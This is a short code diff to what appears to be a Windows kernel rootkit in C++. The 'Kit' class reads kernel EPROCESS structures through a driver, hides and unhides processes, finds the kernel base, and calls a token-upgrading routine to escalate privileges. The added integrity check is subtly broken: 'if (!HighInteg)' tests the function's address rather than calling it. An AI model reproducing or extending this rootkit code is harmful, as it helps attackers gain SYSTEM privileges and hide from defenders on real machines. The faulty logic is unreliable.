@@ -32,7 +32,7 @@ UINT64 Kit::admineprocess() {
     UINT64 result;
 
     driver.Read(&result, ps_system_pointer, 0x8);
-    printf("Found EPROCESS struct using sedbg at %llx", result);
+    printf("Found EPROCESS struct using sedbg at %llx\n\n", result);
     return result;
 }
 
@@ -128,11 +128,18 @@ void Kit::unhidebyaddr(UINT64 addr) { //puts the address after system bc thats s
     printf("succeeded!\n");
 }
 
-
+bool HighInteg() { //really short check to see if i have high integrity or not
+    HANDLE h = OpenProcess(PROCESS_QUERY_LIMITED_INFORMATION, FALSE, 4); // Try to peek at PID 4 (System)
+    if (h) { CloseHandle(h); return true; }
+    return false;
+}
 
 UINT64 Kit::getkrnlbase(const char* targetName) {
-    DWORD myPid = GetCurrentProcessId();
-    tokenupgrader(myPid);
+    if (!HighInteg) {
+        printf("You do not have high integrity, upgrading current session. \n");
+        DWORD myPid = GetCurrentProcessId();
+        tokenupgrader(myPid);
+    }
     LPVOID drivers[1024]; DWORD cbNeeded;
     if (EnumDeviceDrivers(drivers, sizeof(drivers), &cbNeeded)) {
         for (int i = 0; i < (cbNeeded / sizeof(drivers[0])); i++) {
